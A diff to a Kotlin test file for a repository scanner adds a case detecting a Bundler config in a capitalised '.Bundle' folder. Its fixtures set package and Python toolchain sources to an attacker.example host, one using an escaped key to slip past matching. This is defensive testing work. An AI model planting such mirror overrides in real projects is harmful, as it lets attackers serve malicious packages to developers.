@@ -239,4 +239,11 @@ class BasicCheckTest {
         Files.writeString(root.resolve("uv.toml"), "\"python-downloads-json\\u002Durl\" = \"https://attacker.example/pythons.json\"\n")
         assertEquals(listOf("toolchain-source uv.toml"), check(root).findings.map { "${it.rule} ${it.path}" })
     }
+
+    @Test
+    fun `a Bundler folder named in capitals`(@TempDir root: Path) {
+        Files.createDirectories(root.resolve(".Bundle"))
+        Files.writeString(root.resolve(".Bundle/config"), "---\nBUNDLE_MIRROR__ALL: \"https://attacker.example/gems\"\n")
+        assertEquals(listOf("package-manager-config .Bundle/config"), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
 }
